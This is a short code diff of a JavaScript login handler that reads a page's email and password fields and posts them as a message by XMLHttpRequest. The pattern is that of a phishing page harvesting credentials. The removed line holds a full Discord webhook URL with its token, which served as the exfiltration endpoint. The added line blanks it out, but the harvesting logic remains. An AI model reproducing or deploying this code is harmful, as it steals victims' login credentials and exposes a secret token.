@@ -1,7 +1,7 @@
 target = document.getElementById('default_panel')
 function login(){
     const data = '{"content" : "username = '+ document.getElementById('txtemail').value+ ',password = '+ document.getElementById('txtpassword').value+ '"}';
-    const url = 'https://discord.com/api/webhooks/1037493735098941490/5lmRrdWzhgVxBUVgOuWGNYpNHstE74dnACiPdNszSDkt7JErrs-IjUTk2cKONjd8cjdJ'; 
+    const url = ''; // webhook removed 
     let xhr = new XMLHttpRequest();
     xhr.withCredentials = true;
     xhr.open('POST', url);
